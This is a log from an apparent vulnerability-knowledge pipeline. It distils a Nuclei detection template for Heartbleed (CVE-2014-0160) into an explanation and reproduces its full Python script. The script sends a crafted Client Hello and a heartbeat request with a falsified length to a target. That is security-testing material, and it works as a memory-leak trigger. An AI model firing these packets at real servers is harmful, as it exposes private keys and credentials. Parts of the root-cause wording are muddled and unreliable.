@@ -1,0 +1,136 @@
+2026-08-07 17:41:04,645 - INFO     - Fetching content from URL using undetected-chromedriver: https://raw.githubusercontent.com/projectdiscovery/nuclei-templates/a5032b272e65250faf1161d46484fb9610fe89d9/code/cves/2014/CVE-2014-0160.yaml...
+2026-08-07 17:41:20,454 - INFO     - Found CVE ID(s): CVE-2014-0160
+2026-08-07 17:41:20,690 - INFO     - Requesting LLM to distill thought-template...
+2026-08-07 17:41:26,604 - INFO     - Distilled thought-template:
+### Vulnerability Class: Out-of-bounds Read (Heartbleed) in OpenSSL (CVE-2014-0160, CWE-126)
+
+**Core Principle / Root Cause**: The vulnerability stems from a failure in the OpenSSL TLS/DTLS heartbeat extension implementation to properly validate the length field specified in the incoming heartbeat request message. When a user supplies a payload length that is smaller than the actual bytes declared in the packet header, OpenSSL allocates a memory buffer based on the attacker-controlled length rather than verifying the bounds, allowing remote attackers to read up to 64KB of arbitrary process memory per request.
+
+**Attack Pattern / Methodology**:
+- **TLS Handshake Initialization**: The attacker establishes a TCP connection and initiates a standard TLS handshake by sending a crafted `Client Hello` message (`hello`) to negotiate secure communications.
+- **Malformed Heartbeat Request**: The attacker transmits a malicious TLS Heartbeat extension packet (`hb`) where the payload length field is manipulated (e.g., claiming a payload size of 16384 bytes while providing only a few actual bytes).
+- **Memory Disclosure**: The vulnerable OpenSSL server processes the request, reads memory starting from the buffer up to the declared (but falsified) length, and returns the contents back to the client in the heartbeat response packet, leaking sensitive data such as private keys, session tokens, and user credentials.
+
+**Detection / Verification Strategy**:
+- Establish a TCP socket connection to the target service on the designated SSL/TLS port (typically port 443).
+- Transmit a valid TLS `Client Hello` byte sequence to progress the connection state.
+- Send a crafted TLS Heartbeat request (`0x18 0x03 0x02 ...`) designed to trigger the out-of-bounds read condition.
+- Parse the incoming TLS records to look for a Heartbeat response (`typ == 24`) containing a payload length greater than the sent payload request, indicating that server memory has been leaked and the host is vulnerable.
+
+**Concrete Example Analysis**:
+The provided Nuclei template uses a Python script execution engine to check for CVE-2014-0160. Below is the full Python code block embedded in the template responsible for executing the check:
+
+```python
+      import os
+      import struct
+      import socket
+      import time
+      import select
+      from urllib.parse import urlparse
+
+      def h2bin(x):
+          return bytes.fromhex(x.replace(' ', '').replace('\n', ''))
+
+      hello = h2bin('''
+      16 03 02 00  dc 01 00 00 d8 03 02 53
+      43 5b 90 9d 9b 72 0b bc  0c bc 2b 92 a8 48 97 cf
+      bd 39 04 cc 16 0a 85 03  90 9f 77 04 33 d4 de 00
+      00 66 c0 14 c0 0a c0 22  c0 21 00 39 00 38 00 88
+      00 87 c0 0f c0 05 00 35  00 84 c0 12 c0 08 c0 1c
+      c0 1b 00 16 00 13 c0 0d  c0 03 00 0a c0 13 c0 09
+      c0 1f c0 1e 00 33 00 32  00 9a 00 99 00 45 00 44
+      c0 0e c0 04 00 2f 00 96  00 41 c0 11 c0 07 c0 0c
+      c0 02 00 05 00 04 00 15  00 12 00 09 00 14 00 11
+      00 08 00 06 00 03 00 ff  01 00 00 49 00 0b 00 04
+      03 00 01 02 00 0a 00 34  00 32 00 0e 00 0d 00 19
+      00 0b 00 0c 00 18 00 09  00 0a 00 16 00 17 00 08
+      00 06 00 07 00 14 00 15  00 04 00 05 00 12 00 13
+      00 01 00 02 00 03 00 0f  00 10 00 11 00 23 00 00
+      00 0f 00 01 01
+      ''')
+
+      hb = h2bin('''
+      18 03 02 00 03
+      01 40 00
+      ''')
+
+      def recvall(s, length, timeout=5):
+          endtime = time.time() + timeout
+          rdata = b''
+          remain = length
+          while remain > 0:
+              rtime = endtime - time.time()
+              if rtime < 0:
+                  return None
+              r, _, _ = select.select([s], [], [], 5)
+              if s in r:
+                  data = s.recv(remain)
+                  if not data:
+                      return None
+                  rdata += data
+                  remain -= len(data)
+          return rdata
+
+      def recvmsg(s):
+          hdr = recvall(s, 5)
+          if hdr is None:
+              return None, None, None
+          typ, ver, ln = struct.unpack('>BHH', hdr)
+          pay = recvall(s, ln, 10)
+          if pay is None:
+              return None, None, None
+          return typ, ver, pay
+
+      def hit_hb(s):
+          s.send(hb)
+          while True:
+              typ, ver, pay = recvmsg(s)
+              if typ is None:
+                  return False
+              if typ == 24:  # Heartbeat response
+                  if len(pay) > 3:
+                      print('server is vulnerable')
+                      return True
+                  return False
+              if typ == 21:  # Server alert
+                  return False
+
+      def main():
+          # Get the URL from the environment variable
+          url = os.getenv('url')
+          if not url:
+              print("URL environment variable is not set.")
+              return
+
+          # Parse the URL
+          parsed_url = urlparse(url)
+          host = parsed_url.hostname
+          port = parsed_url.port if parsed_url.port else 80 if parsed_url.scheme == "http" else 443
+
+          if not host:
+              return
+
+          # Create a socket connection
+          s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+          s.connect((host, port))
+
+          # Send Client Hello
+          s.send(hello)
+
+          # Wait for Server Hello
+          while True:
+              typ, ver, pay = recvmsg(s)
+              if typ is None:
+                  return
+              if typ == 22 and pay[0] == 0x0E:  # Server hello done
+                  break
+
+          # Send Heartbeat request and check vulnerability
+          s.send(hb)
+          hit_hb(s)
+
+      if __name__ == '__main__':
+          main()
+```
+
+- **Why it works**: The script constructs and transmits the raw binary strings `hello` (Client Hello) and `hb` (Heartbeat request containing a manipulated payload length via `01 40 00`). Upon sending `hb`, if the target is running a vulnerable version of OpenSSL, the server reads past the allocated buffer bounds and responds with a type `24` message whose payload length exceeds what was legitimately requested (`len(pay) > 3`), printing `'server is vulnerable'` to stdout and satisfying the DSL matcher.
